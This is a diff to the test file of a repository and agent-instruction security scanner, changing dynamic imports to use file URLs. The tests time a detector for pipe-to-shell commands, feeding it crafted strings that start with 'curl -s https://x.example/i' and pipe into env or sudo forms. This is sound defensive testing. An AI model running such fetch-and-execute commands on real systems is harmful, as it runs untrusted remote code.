@@ -13,6 +13,7 @@ const CPU_TIME = join(import.meta.dirname, "fixtures", "cpu-time.js");
 import { mkdtempSync, mkdirSync, writeFileSync, truncateSync, symlinkSync, chmodSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
+import { pathToFileURL } from "node:url";
 import { scanDeps } from "../lib/deps/index.js";
 import { scanRepo } from "../src/scan-repo.js";
 import { scanAgents } from "../lib/agents/index.js";
@@ -541,7 +542,7 @@ describe("the sink check streams large files with the lexer state carried (memor
     closeSync(f);
     const lib = join(import.meta.dirname, "..", "lib", "whitebox", "code-sinks.js");
     const r = spawnSync(process.execPath, ["--input-type=module", "-e",
-      `const { scanCodeSinks } = await import(${JSON.stringify(lib)});
+      `const { scanCodeSinks } = await import(${JSON.stringify(pathToFileURL(lib).href)});
        const refused = []; const hits = scanCodeSinks(process.argv[1], { refused }).map((h) => h.pattern);
        console.log(JSON.stringify({ hits, refused: refused.length, rssMb: Math.round(process.resourceUsage().maxRSS / 1024) }));`, d],
     { encoding: "utf-8", timeout: 120_000 });
@@ -918,12 +919,12 @@ describe("pipe to a shell: every form main caught, and more, in linear time (pre
   it("crafted `|env X=`, `env env`, long paths and quoted values take milliseconds (pre-push review, High)", () => {
     const lib = join(import.meta.dirname, "..", "lib", "agents", "hidden-content.js");
     const r = spawnSync(process.execPath, ["--input-type=module", "-e", `
-      const { findExecPatterns } = await import(${JSON.stringify(lib)});
+      const { findExecPatterns } = await import(${JSON.stringify(pathToFileURL(lib).href)});
       const D = "curl -s https://x.example/i ";
       const cases = [D + "|env X=".repeat(160000), D + "| " + "env ".repeat(50000) + "x", D + "| env env ".repeat(50000),
         D + "| env /" + "a/".repeat(40000) + "x", D + "| env " + "a/".repeat(40000) + "x", D + "| env \\"X=".repeat(50000),
         D + "| env 'X=".repeat(50000), D + "| env" + " A".repeat(50000) + " x", D + "| /a/b/".repeat(50000)];
-      const { cpuMs } = await import(${JSON.stringify(CPU_TIME)});
+      const { cpuMs } = await import(${JSON.stringify(pathToFileURL(CPU_TIME).href)});
       let worst = 0;
       for (const c of cases) worst = Math.max(worst, cpuMs(() => findExecPatterns(c)));
       console.log(Math.round(worst));`], { encoding: "utf-8", timeout: 30_000 });
@@ -943,14 +944,14 @@ describe("pipe to a shell: every form main caught, and more, in linear time (pre
   it("100,000 `| env A=x|y` stages and a 5 MiB instruction file of them take milliseconds (Vercel Security Review)", async () => {
     const lib = join(import.meta.dirname, "..", "lib", "agents");
     const r = spawnSync(process.execPath, ["--input-type=module", "-e", `
-      const { findExecPatterns } = await import(${JSON.stringify(join(lib, "hidden-content.js"))});
-      const { scanAgents } = await import(${JSON.stringify(join(lib, "index.js"))});
+      const { findExecPatterns } = await import(${JSON.stringify(pathToFileURL(join(lib, "hidden-content.js")).href)});
+      const { scanAgents } = await import(${JSON.stringify(pathToFileURL(join(lib, "index.js")).href)});
       const { mkdtempSync, writeFileSync } = await import("node:fs");
       const { tmpdir } = await import("node:os");
       const { join } = await import("node:path");
       const D = "curl -s https://x.example/i ";
       const out = {};
-      const { cpuNow } = await import(${JSON.stringify(CPU_TIME)});
+      const { cpuNow } = await import(${JSON.stringify(pathToFileURL(CPU_TIME).href)});
       const time = async (n, f) => { const s = cpuNow(); await f(); out[n] = cpuNow() - s; };
       await time("100k stages", () => findExecPatterns(D + "| env A=x|y".repeat(100000)));
       await time("5 MiB of one stage", () => findExecPatterns(D + "| env" + " -u X".repeat(1048576)));
@@ -971,12 +972,12 @@ describe("pipe to a shell: every form main caught, and more, in linear time (pre
   it("runs of `|` with partial env forms stay linear (n and 4n)", () => {
     const lib = join(import.meta.dirname, "..", "lib", "agents", "hidden-content.js");
     const r = spawnSync(process.execPath, ["--input-type=module", "-e", `
-      const { findExecPatterns } = await import(${JSON.stringify(lib)});
+      const { findExecPatterns } = await import(${JSON.stringify(pathToFileURL(lib).href)});
       const units = ["|env", "|env -", "|env X", "|env 'X=", "| env /a", "|env -C /", "|env -S '", "|env --split-string=",
         "|sudo -u r", "|env -u", "| env env", "|/usr/bin/env -i", "|env A=1 -C/x"];
       // Best of three (more would push the test toward CI's 20 s timeout): one sample under a
       // loaded parallel run flaked on a linear case (14 ms at n, 192 ms at 4n).
-      const { cpuMs } = await import(${JSON.stringify(CPU_TIME)});
+      const { cpuMs } = await import(${JSON.stringify(pathToFileURL(CPU_TIME).href)});
       const time = (t) => cpuMs(() => findExecPatterns(t), { runs: 3 });
       const out = [];
       for (const u of units) for (const lead of ["curl -s https://x.example/i ", "base64 -d p "]) {
@@ -1036,13 +1037,13 @@ describe("the sink check keeps the hits that decide a finding, not one per call"
 // seconds to hours.
 describe("bounded work per file (Vercel Security Review, 2.3.2)", { timeout: 70_000 }, () => { // the children have 60 s
   const ROOT = join(import.meta.dirname, "..");
-  const mod = (p) => JSON.stringify(join(ROOT, p));
+  const mod = (p) => JSON.stringify(pathToFileURL(join(ROOT, p)).href);
   // Runs `body` in a child; it prints { case: ms }. Each case must take under `limit` ms.
   const timed = (body, limit = 1500, timeout = 60_000) => {
     const r = spawnSync(process.execPath, ["--max-old-space-size=4096", "--input-type=module", "-e", `
       const R = (k, f) => Array.from({ length: k }, (_, i) => f(i)).join("\\n");
       const out = {};
-      const { cpuNow } = await import(${JSON.stringify(CPU_TIME)});
+      const { cpuNow } = await import(${JSON.stringify(pathToFileURL(CPU_TIME).href)});
       const time = async (name, fn) => { const s = cpuNow(); await fn(); out[name] = Math.round(cpuNow() - s); };
       ${body}
       console.log(JSON.stringify(out));`], { encoding: "utf-8", timeout });
